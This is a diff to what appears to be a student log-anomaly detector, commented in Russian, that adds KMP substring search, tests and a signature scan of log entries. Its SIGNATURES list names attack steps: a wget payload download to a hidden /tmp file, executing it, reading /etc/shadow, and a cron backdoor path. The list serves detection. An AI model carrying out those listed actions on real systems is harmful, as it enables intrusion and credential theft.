@@ -32,6 +32,15 @@ WINDOW = 10.0  # ширина скользящего окна, секунд (ф�
 BURST_TYPES = ("login", "net_conn", "exec")
 BURST_THRESHOLD = 10
 
+SIGNATURES = [
+    "cmd=wget http://198.51.100.7/payload.bin -O /tmp/.cache.bin",
+    "cmd=chmod +x /tmp/.cache.bin",
+    "cmd=/tmp/.cache.bin",
+    "path=/etc/shadow",
+    "target=root method=sudo-misconfig",
+    "path=/etc/cron.d/backdoor",
+]
+
 # ---------------------------------------------------------------------------
 # 1. Хеш-таблица с цепочечным хешированием (переносится из ЛР 8)
 # ---------------------------------------------------------------------------
@@ -172,26 +181,66 @@ def burst_windows(
     return result
 
 
-def find_all(text: str, pattern: str) -> list[int]:
-    """Все вхождения pattern в text, включая перекрывающиеся.
+def prefix_function(pattern: str) -> list[int]:
+    """Префикс-функция из ЛР 7: длины наибольших собственных префиксов-суффиксов."""
+    m = len(pattern)
+    pi = [0] * m
+    k = 0
+    for i in range(1, m):
+        while True:
+            if pattern[i] == pattern[k]:
+                k += 1
+                break
+            if k == 0:
+                break
+            k = pi[k - 1]
+        pi[i] = k
+    return pi
 
-    Реализуется алгоритмом из ЛР 7 — КМП или Бойер–Мур; выбор обосновать
-    в отчёте (длины сигнатур, размер алфавита, характер текста).
-    Ожидаемая сложность: TODO.
+
+def find_all(text: str, pattern: str, pi: list[int] | None = None) -> list[int]:
+    """КМП из ЛР 7: все позиции вхождений, включая перекрывающиеся.
+
+    Время O(len(text) + len(pattern)), с готовой pi — O(len(text)).
     """
-    # TODO: префикс-функция (КМП) либо таблицы сдвигов (Бойер–Мур)
-    raise NotImplementedError
+    m = len(pattern)
+    if m == 0 or m > len(text):
+        return []
+
+    if pi is None:
+        pi = prefix_function(pattern)
+    occurrences: list[int] = []
+    k = 0
+    for i, char in enumerate(text):
+        while True:
+            if char == pattern[k]:
+                k += 1
+                break
+            if k == 0:
+                break
+            k = pi[k - 1]
+        if k == m:
+            occurrences.append(i - m + 1)
+            k = pi[m - 1]
+
+    return occurrences
 
 
-def find_signatures(records: list[Record],
-                    signatures: list[str]) -> list[tuple[int, str, int]]:
+def find_signatures(
+    records: list[Record], signatures: list[str]
+) -> list[tuple[int, str, int]]:
     """Сигнатурные аномалии: вхождения сигнатур в поле details.
 
     Возвращает список (номер строки журнала с нуля, сигнатура, позиция
     вхождения в details), в порядке просмотра журнала. Использует find_all.
     """
-    # TODO: пройти по записям, для каждой сигнатуры вызвать find_all
-    raise NotImplementedError
+    prepared = [(signature, prefix_function(signature)) for signature in signatures]
+    result: list[tuple[int, str, int]] = []
+    for line, (_, _, _, details) in enumerate(records):
+        for signature, pi in prepared:
+            for position in find_all(details, signature, pi):
+                result.append((line, signature, position))
+    return result
 
 
 def load_answer_positions(path: str) -> set[int]:
@@ -220,6 +269,8 @@ def detector_metrics(found_lines: set[int],
 
 def _naive_substring_positions(text: str, pattern: str) -> list[int]:
     """Эталон для поиска сигнатур: все вхождения через str.find (с перекрытиями)."""
+    if not pattern:
+        return []
     positions: list[int] = []
     start = 0
     while True:
@@ -377,17 +428,92 @@ def self_check_windows(seed: int) -> None:
     print("self_check_windows: OK")
 
 
+def check_signatures(
+    records: list[Record], signatures: list[str], found: list[tuple[int, str, int]]
+) -> None:
+    """Сверить строки, сигнатуры и позиции с наивным поиском."""
+    reference = [
+        (line, signature, position)
+        for line, (_, _, _, details) in enumerate(records)
+        for signature in signatures
+        for position in _naive_substring_positions(details, signature)
+    ]
+    expect(found == reference, "расхождение со str.find")
+
+
+def self_check_signatures(seed: int) -> None:
+    """Проверить префикс-функцию и КМП на граничных и случайных случаях."""
+    expect(prefix_function("ababaca") == [0, 0, 1, 2, 3, 0, 1], "ошибка pi")
+    expect(prefix_function("aaaa") == [0, 1, 2, 3], "ошибка pi для повторений")
+    expect(prefix_function("") == [], "ошибка pi пустого шаблона")
+
+    cases = [
+        ("", "a", []),
+        ("abc", "", []),
+        ("ab", "aba", []),
+        ("abc", "abc", [0]),
+        ("abc", "x", []),
+        ("aaaaa", "a", [0, 1, 2, 3, 4]),
+        ("aaaaa", "aaa", [0, 1, 2]),
+        ("abababa", "aba", [0, 2, 4]),
+        ("шашаша", "шаша", [0, 2]),
+    ]
+    for text, pattern, expected in cases:
+        expect(find_all(text, pattern) == expected, "ошибка граничного случая КМП")
+        expect(
+            find_all(text, pattern) == _naive_substring_positions(text, pattern),
+            "ошибка КМП",
+        )
+
+    text = "abababa segfault at 0xdead segfault"
+    records: list[Record] = [
+        (0.0, "kernel", "MSG", text),
+        (1.0, "segfault", "aba", "aaaaa"),
+    ]
+    signatures = ["aba", "segfault", "aaa", "нет такой строки", ""]
+    found = find_signatures(records, signatures)
+    expected_matches = [
+        (0, "aba", 0),
+        (0, "aba", 2),
+        (0, "aba", 4),
+        (0, "segfault", 8),
+        (0, "segfault", 27),
+        (1, "aaa", 0),
+        (1, "aaa", 1),
+        (1, "aaa", 2),
+    ]
+    expect(
+        found == expected_matches, "ошибка поиска нескольких сигнатур по полю details"
+    )
+    check_signatures(records, signatures, found)
+    expect(find_signatures([], signatures) == [], "ошибка пустого журнала")
+    expect(find_signatures(records, []) == [], "ошибка пустого набора сигнатур")
+
+    rng = random.Random(seed)
+    for _ in range(200):
+        alphabet = rng.choice(("ab", "abc123=/._- "))
+        text = "".join(rng.choice(alphabet) for _ in range(rng.randint(0, 100)))
+        pattern = "".join(rng.choice(alphabet) for _ in range(rng.randint(0, 15)))
+        if text and rng.randrange(2):
+            start = rng.randrange(len(text))
+            pattern = text[start : start + rng.randint(1, 15)]
+        expected = _naive_substring_positions(text, pattern)
+        expect(
+            find_all(text, pattern) == expected,
+            "расхождение КМП на случайном тексте",
+        )
+        expect(
+            find_all(text, pattern, prefix_function(pattern)) == expected,
+            "расхождение КМП с готовой pi",
+        )
+    print("self_check_signatures: OK")
+
+
 def self_check(seed: int) -> None:
     """Граничные и типовые случаи + сверка с эталонами из стандартной библиотеки."""
     self_check_frequencies(seed)
     self_check_windows(seed)
-
-    # --- поиск сигнатур: перекрытия, отсутствие вхождений, сверка с str.find ---
-    text = "abababa segfault at 0xdead segfault"
-    for pattern in ("aba", "segfault", "нет такой строки", "a"):
-        assert find_all(text, pattern) == _naive_substring_positions(text, pattern)
-    rec: list[Record] = [(0.0, "kernel", "MSG", text)]
-    assert [(0, "segfault", 8), (0, "segfault", 27)] == find_signatures(rec, ["segfault"])
+    self_check_signatures(seed)
 
     # --- метрики детектора: типовой случай и пустые множества ---
     precision, recall = detector_metrics({1, 2, 3}, {2, 3, 4})
@@ -442,10 +568,12 @@ def main() -> None:
     ap.add_argument(
         "--threshold", type=int, default=BURST_THRESHOLD, help="порог всплеска"
     )
+    ap.add_argument("--signature", nargs="+", default=SIGNATURES, help="сигнатуры")
     args = ap.parse_args()
     records = parse_log(args.log)
     self_check_frequencies(30 + args.variant)
     self_check_windows(30 + args.variant)
+    self_check_signatures(30 + args.variant)
     frequencies = event_frequencies(records)
     check_frequencies(records, frequencies)
     print(f"Вариант {args.variant}. Записей: {len(records)}")
@@ -461,6 +589,14 @@ def main() -> None:
         print(f"{event_type}: {len(windows)} окон")
         for start, end, count in windows:
             print(f"{start};{end};{count}")
+
+    found = find_signatures(records, args.signature)
+    check_signatures(records, args.signature, found)
+    print(f"\nСигнатурные аномалии: {len(found)} вхождений")
+    print("line;signature;position")
+    for line, signature, position in found:
+        print(f"{line};{signature};{position}")
+    print("Сверка со str.find: OK")
 
 
 if __name__ == "__main__":
